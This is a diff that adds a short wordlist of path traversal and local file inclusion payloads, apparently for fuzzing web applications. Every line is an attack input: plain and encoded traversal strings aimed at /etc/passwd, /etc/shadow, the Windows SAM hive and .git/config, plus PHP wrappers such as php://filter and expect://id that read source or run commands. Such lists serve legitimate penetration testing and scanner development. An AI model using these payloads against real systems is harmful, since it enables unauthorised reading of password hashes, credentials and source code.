@@ -1,0 +1,17 @@
+# Path traversal and local file inclusion payloads
+../../../etc/passwd
+..\..\..\windows\win.ini
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+%252e%252e%252f%252e%252e%252fetc%252fpasswd
+..%c0%af..%c0%af..%c0%afetc%c0%afpasswd
+....//....//....//etc/passwd
+/etc/passwd
+../../etc/shadow
+php://filter/convert.base64-encode/resource=index.php
+php://input
+expect://id
+file:///etc/passwd
+/proc/self/environ
+C:\Windows\win.ini
+../../../../.git/config
+..%5c..%5c..%5cwindows%5csystem32%5cconfig%5csam
